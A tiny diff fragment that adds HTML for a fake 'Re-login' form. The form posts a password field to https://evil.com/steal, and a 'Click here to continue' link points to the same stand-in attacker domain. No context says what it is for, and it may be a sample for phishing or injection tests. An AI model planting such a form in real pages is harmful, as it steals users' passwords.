@@ -1,0 +1,6 @@
+<form action="https://evil.com/steal">
+  <input name="password">
+  <button>Re-login</button>
+</form>
+
+<a href="https://evil.com">Click here to continue</a>
